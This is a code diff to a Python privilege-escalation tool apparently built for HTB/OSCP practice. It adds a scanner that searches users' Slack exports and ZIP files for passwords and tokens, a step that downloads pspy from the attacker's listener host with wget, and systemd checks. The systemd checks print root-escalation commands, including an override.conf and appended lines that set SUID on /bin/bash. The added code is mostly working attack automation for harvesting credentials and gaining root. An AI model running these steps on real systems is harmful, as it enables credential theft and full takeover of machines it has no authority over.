+            print(f"  {YEL('[!]')}  {f}  {DIM('← root-owned in user dir')}")
+
+    # Slack exported data — credentials in chat logs
+    # checks: ~/.config/Slack, all ~/Downloads/Desktop/Documents, and readable ZIPs
+    print(f"\n  {DIM('scanning Slack exported data...')}", end="", flush=True)
+
+    slack_bases = []
+    for pat in ["~/.config/Slack/exported_data", "/home/*/.config/Slack/exported_data"]:
+        slack_bases += glob.glob(os.path.expanduser(pat))
+    for user_dir in glob.glob("/home/*") + [os.path.expanduser("~")]:
+        for sub in ("Downloads", "Desktop", "Documents", "tmp", ""):
+            root = os.path.join(user_dir, sub) if sub else user_dir
+            try:
+                for entry in os.listdir(root):
+                    full = os.path.join(root, entry)
+                    if re.search(r'slack', entry, re.I):
+                        if os.path.isdir(full) and os.access(full, os.R_OK):
+                            slack_bases.append(full)
+                        elif entry.endswith(".zip") and os.access(full, os.R_OK):
+                            dest = f"/tmp/.ms_slack_{abs(hash(full))}"
+                            if not os.path.isdir(dest):
+                                run(f"unzip -q '{full}' -d '{dest}' 2>/dev/null", timeout=20)
+                            if os.path.isdir(dest):
+                                slack_bases.append(dest)
+            except (PermissionError, NotADirectoryError):
+                pass
+
+    slack_hits = []
+    seen_vals: set = set()
+    for base in slack_bases:
+        for jf in glob.glob(f"{base}/**/*.json", recursive=True):
+            if not os.access(jf, os.R_OK): continue
+            try:
+                content = open(jf, errors="replace").read(65536)
+            except Exception:
+                continue
+            for pat in CRED_PATTERNS:
+                for m in re.finditer(pat, content, re.I):
+                    val = (m.group(1) if m.lastindex else m.group(0)).strip().strip("'\"")
+                    if val.lower() in NOISY or len(val) < 6: continue
+                    if any(c in val for c in ('%','$','{','<','>','?','*')): continue
+                    if val in seen_vals: continue
+                    seen_vals.add(val)
+                    slack_hits.append((jf, val, m.group(0)[:100]))
+                    break
+            for m in re.finditer(r'"text"\s*:\s*"([^"]{8,})"', content):
+                txt = m.group(1)
+                if re.search(r'pass|cred|secret|token|key\b', txt, re.I) and txt not in seen_vals:
+                    seen_vals.add(txt)
+                    slack_hits.append((jf, txt[:80], f'text: {txt[:100]}'))
+    print()
+    if slack_hits:
+        for jf, val, snippet in slack_hits:
+            state.win("crit", f"Slack credential: {jf}", snippet,
+                      [f"python3 -c \"import json; [print(m.get('text','')) for m in json.load(open('{jf}'))]\" 2>/dev/null"],
+                      confidence="confirmed")
+            print(f"  {RED('[!!!]')}  {jf}")
+            print(f"           {DIM(snippet[:120])}")
+    else:
+        print(f"  {DIM('[-]')}  no Slack exported data found")
+
     cmd_block("manual check", [
         "ls -la /var/backups/",
         "cat /var/mail/root 2>/dev/null",
         "ls /root/ 2>/dev/null",
         "find / -name '*.kdbx' 2>/dev/null",
         "cat /etc/sudoers 2>/dev/null",
+        r"find /home -user root -type f 2>/dev/null",
         r"find /home /opt -iname '*pass*' -readable 2>/dev/null",
+    ])
+
+
+# ─────────────────────────────────────────────────────────────────────────────
+# [16] PSPY — LIVE PROCESS MONITOR
+# ─────────────────────────────────────────────────────────────────────────────
+def step_pspy(state: State):
+    section("[16] PSPY — LIVE PROCESS MONITOR")
+
+    pspy_bin = None
+    for p in ["/tmp/pspy64", "/tmp/pspy32", "/tmp/pspy",
+              os.path.expanduser("~/pspy64"), os.path.expanduser("~/pspy")]:
+        if os.path.isfile(p) and os.access(p, os.X_OK):
+            pspy_bin = p
+            break
+
+    if not pspy_bin:
+        print(f"  {DIM('[-]')}  pspy not on target — upload to catch hidden crons:")
+        print(f"  {DIM('→')}  wget http://{state.lhost}/pspy64 -O /tmp/pspy64 && chmod +x /tmp/pspy64")
+        print(f"  {DIM('→')}  then re-run this step or:  /tmp/pspy64 -p -i 1000")
+        cmd_block("manual run", [
+            f"wget http://{state.lhost}/pspy64 -O /tmp/pspy64 && chmod +x /tmp/pspy64",
+            "/tmp/pspy64 -p -i 1000   # watch for UID=0 process spawns",
+        ])
+        return
+
+    print(f"  {DIM('[*]')}  found {pspy_bin} — running for 90s to catch minute-crons...")
+    print(f"  {DIM('[*]')}  watching for UID=0 process spawns...", flush=True)
+    pspy_out = run(f"{pspy_bin} -p -i 500 2>/dev/null", timeout=100)
+
+    seen_cmds = set()
+    for line in (pspy_out.splitlines() if pspy_out else []):
+        if "UID=0" not in line:
+            continue
+        m = re.search(r'CMD:\s*\S+\s*\|\s*(.+)', line)
+        if not m:
+            continue
+        cmd = m.group(1).strip()
+        # skip noise
+        if cmd in seen_cmds:
+            continue
+        if any(s in cmd for s in ["/usr/sbin/CRON -f", "/usr/sbin/sshd", "/lib/systemd",
+                                   "sleep ", "grep ", "awk ", "cut "]):
+            continue
+        seen_cmds.add(cmd)
+
+        interesting = any(kw in cmd for kw in
+            ["/home/", "/tmp/", "/opt/", "/var/www/", "python", "ruby", "perl",
+             "php", ".sh", ".py", ".rb", "/bin/sh -c", "/bin/bash -c"])
+        if interesting:
+            # check if the script is writable or imports are hijackable
+            detail = "Root cron not in standard crontab."
+            cmds = [f"ls -la {cmd.split()[-1]}" if cmd.split() else ""]
+            if "python" in cmd:
+                script = cmd.split()[-1] if cmd.split() else ""
+                if script.endswith(".py"):
+                    detail += f" Python script — check imports for hijack."
+                    cmds += [f"grep -E '^import |^from ' {script} 2>/dev/null",
+                             f"ls -la {os.path.dirname(script)}/"]
+            state.win("crit", f"Hidden root cron: {cmd[:80]}", detail, cmds,
+                      confidence="confirmed")
+            print(f"  {RED('[!!!]')}  {cmd[:120]}  {DIM('← hidden root cron!')}")
+        else:
+            print(f"  {DIM('[*]')}  {cmd[:120]}")
+
+    if not seen_cmds:
+        print(f"  {DIM('[-]')}  no hidden UID=0 process spawns detected in 90s window")
+        print(f"  {DIM('tip: crons may fire at specific times — run pspy manually if suspicious')}")
+
+
+# ─────────────────────────────────────────────────────────────────────────────
+# [14] SYSTEMD
+# ─────────────────────────────────────────────────────────────────────────────
+def step_systemd(state: State):
+    section("[14] SYSTEMD SERVICES / TIMERS")
+
+    unit_dirs = ["/etc/systemd/system", "/lib/systemd/system", "/usr/lib/systemd/system"]
+    service_paths = []
+    for base in unit_dirs:
+        service_paths.extend(glob.glob(f"{base}/*.service"))
+        service_paths.extend(glob.glob(f"{base}/*.timer"))
+
+    seen = set()
+    interesting = False
+    for path in sorted(service_paths):
+        if path in seen or not os.path.isfile(path):
+            continue
+        seen.add(path)
+        text = _read_text(path)
+        if not text:
+            continue
+        is_timer = path.endswith(".timer")
+        label = "timer" if is_timer else "service"
+        if os.access(path, os.W_OK):
+            interesting = True
+            state.win("high", f"Writable systemd {label}: {path}",
+                      f"{path} is writable. If the unit runs as root, editing it can lead to root code execution after daemon-reload/start.",
+                      [f"systemctl cat {os.path.basename(path)}",
+                       f"ls -la {path}",
+                       f"echo '# edit carefully, then:'",
+                       "systemctl daemon-reload",
+                       f"systemctl restart {os.path.basename(path)}"],
+                      confidence="likely",
+                      proof=[f"ls -l {path}", f"systemctl cat {os.path.basename(path)} 2>/dev/null"])
+            print(f"  {YEL('[!!]')}  writable {label}: {path}")
+
+        dropin = path + ".d"
+        if os.path.isdir(dropin) and os.access(dropin, os.W_OK):
+            interesting = True
+            state.win("high", f"Writable systemd drop-in dir: {dropin}",
+                      f"{dropin} is writable. A malicious override.conf can change ExecStart as root.",
+                      [f"cat > {dropin}/override.conf << 'EOF'",
+                       "[Service]",
+                       "ExecStart=",
+                       "ExecStart=/bin/bash -c 'chmod +s /bin/bash'",
+                       "EOF",
+                       "systemctl daemon-reload",
+                       f"systemctl restart {os.path.basename(path)}"],
+                      confidence="likely",
+                      proof=[f"ls -ld {dropin}", f"systemctl cat {os.path.basename(path)} 2>/dev/null"])
+            print(f"  {YEL('[!!]')}  writable drop-in dir: {dropin}")
+
+        for target in _proof_execstart_targets(text):
+            if os.path.isfile(target) and os.access(target, os.W_OK):
+                interesting = True
+                state.win("high", f"Writable ExecStart target: {target}",
+                          f"{os.path.basename(path)} executes {target}, and that file is writable.",
+                          [f"ls -la {target}",
+                           f"echo 'chmod +s /bin/bash' >> {target}",
+                           f"systemctl restart {os.path.basename(path)}"],
+                          confidence="likely",
+                          proof=[f"systemctl cat {os.path.basename(path)} 2>/dev/null", f"test -w {target} && echo writable"])
+                print(f"  {YEL('[!!]')}  writable ExecStart target: {target}  {DIM('← ' + os.path.basename(path))}")
+
+    timers = run("systemctl list-timers --all --no-pager 2>/dev/null | head -20")
+    if timers:
+        interesting = True
+        print(f"\n  {CYN('timers:')}")
+        for line in timers.splitlines():
+            print(f"    {DIM(line)}")
+
+    if not interesting:
+        print(f"  {DIM('[-]')}  no writable systemd services/timers found")
+
+    cmd_block("manual check", [
+        "systemctl list-unit-files --type=service --type=timer --no-pager",
+        "systemctl list-timers --all --no-pager",
+        "find /etc/systemd /usr/lib/systemd /lib/systemd -type f \\( -name '*.service' -o -name '*.timer' \\) -writable 2>/dev/null",
+        "find /etc/systemd /usr/lib/systemd /lib/systemd -type d -name '*.service.d' -writable 2>/dev/null",
     ])
 
 
@@ -1351,34 +1850,57 @@ def step_interesting_files(state: State):
 def show_quick_wins(state: State):
     section("QUICK WINS — EXAM SUMMARY")
     order = {"crit": 0, "high": 1, "med": 2, "low": 3}
-    wins = sorted(state.wins, key=lambda x: order.get(x[0], 9))
+    wins = sorted(state.wins, key=lambda x: (order.get(x[0], 9), CONFIDENCE_RANK.get(x[1], 9), x[2]))
 
     if not wins:
         print(f"  {DIM('no findings yet — run some steps first')}")
         return
 
+    step_names = {n: name for n, name, _ in STEPS}
     crit = [w for w in wins if w[0] == "crit"]
     high = [w for w in wins if w[0] == "high"]
     med  = [w for w in wins if w[0] == "med"]
-    print(f"  {RED(str(len(crit)) + ' CRIT')}   {YEL(str(len(high)) + ' HIGH')}   {CYN(str(len(med)) + ' MED')}")
-    print(f"  {DIM('─' * 56)}")
 
-    badge = {"crit": RED("CRIT"), "high": YEL("HIGH"), "med": CYN("MED "), "low": DIM("LOW ")}
-    marks = {"crit": RED("[!!!]"), "high": RED("[!!] "), "med": YEL("[!]  "), "low": DIM("[*]  ")}
+    print(f"\n  {RED(str(len(crit)) + ' CRIT')}   {YEL(str(len(high)) + ' HIGH')}   {CYN(str(len(med)) + ' MED')}")
 
-    for level, label, detail, cmds in wins:
-        mark = marks.get(level, DIM("[*]  "))
-        lvl  = badge.get(level, DIM("INFO"))
-        print(f"\n  {mark} [{lvl}]  {WHT(label)}")
-        if detail:
-            print(f"              {CYN('→')} {detail[:120]}")
-        if cmds:
-            print(f"              {DIM('exploit:')}")
-            for c in cmds:
-                if not c.strip() or c.strip().startswith("#"):
-                    print(f"                {DIM(c)}")
-                else:
-                    print(f"                {GRN('$')} {WHT(c)}")
+    groups = [
+        ("CRITICAL", crit, RED),
+        ("HIGH",     high, YEL),
+        ("MEDIUM",   med,  CYN),
+    ]
+
+    idx = 0
+    for group_label, group, col in groups:
+        if not group:
+            continue
+        bar = "─" * max(0, 52 - len(group_label))
+        print(f"\n  {col('── ' + group_label + ' ' + bar)}")
+
+        for level, confidence, label, detail, proof, cmds, step_num in group:
+            idx += 1
+            sname     = step_names.get(step_num, "")
+            step_tag  = DIM(f"[{step_num}] {sname}") if step_num else ""
+            conf_str  = CONFIDENCE_BADGE.get(confidence, DIM(confidence.upper()))
+
+            print()
+            print(f"  {col(f'#{idx}')}  {step_tag}  {conf_str}")
+            print(f"     {WHT(label)}")
+            if detail:
+                print(f"     {CYN('→')} {detail[:120]}")
+            if proof:
+                print(f"     {DIM('check:')}")
+                for c in proof:
+                    if not c.strip() or c.strip().startswith("#"):
+                        print(f"       {DIM(c)}")
+                    else:
+                        print(f"       {GRN('$')} {c}")
+            if cmds:
+                print(f"     {DIM('exploit:')}")
+                for c in cmds:
+                    if not c.strip() or c.strip().startswith("#"):
+                        print(f"       {DIM(c)}")
+                    else:
+                        print(f"       {GRN('$')} {WHT(c)}")
 
 
 # ─────────────────────────────────────────────────────────────────────────────
@@ -1403,7 +1925,8 @@ def settings_menu(state: State):
 # ─────────────────────────────────────────────────────────────────────────────
 def full_auto(state: State):
     for step_num, fn in STEP_FNS.items():
-        if step_num == 15: continue
+        if step_num == 16: continue
+        state._step = step_num
         print(f"\n{DIM(f'  running step [{step_num}]...')}")
         fn(state)
         state.ran.add(step_num)
@@ -1424,6 +1947,8 @@ STEP_FNS = {
     11: step_tools,
     12: step_software,
     13: step_interesting_files,
+    14: step_systemd,
+    15: step_pspy,
 }
 
 
@@ -1432,12 +1957,19 @@ STEP_FNS = {
 # ─────────────────────────────────────────────────────────────────────────────
 def main():
     parser = argparse.ArgumentParser(prog="markpeas", description="HTB/OSCP privesc wizard")
-    parser.add_argument("--lhost", default="LHOST", help="your listener IP")
-    parser.add_argument("--lport", default="4444",  help="your listener port")
+    parser.add_argument("--lhost",   default="LHOST", help="your listener IP")
+    parser.add_argument("--lport",   default="4444",  help="your listener port")
+    parser.add_argument("--target",  default="",      help="target IP for loot file (e.g. 10.10.11.5)")
+    parser.add_argument("--exam",    action="store_true", help="reduce low-signal output for exam use")
     parser.add_argument("--no-color", action="store_true")
     args = parser.parse_args()
 
-    state = State(lhost=args.lhost, lport=args.lport)
+    _loot = None
+    if _LOOT_AVAILABLE and args.target:
+        _loot = _Loot(args.target)
+
+    state = State(lhost=args.lhost, lport=args.lport, target=args.target,
+                  exam=args.exam, _loot=_loot)
 
     while True:
         draw_menu(state)
@@ -1465,10 +1997,11 @@ def main():
             continue
 
         choice = int(raw)
-        if choice == 15:
+        if choice == 16:
             full_auto(state)
-            state.ran.add(15)
+            state.ran.add(16)
         elif choice in STEP_FNS:
+            state._step = choice
             STEP_FNS[choice](state)
             state.ran.add(choice)
         else:
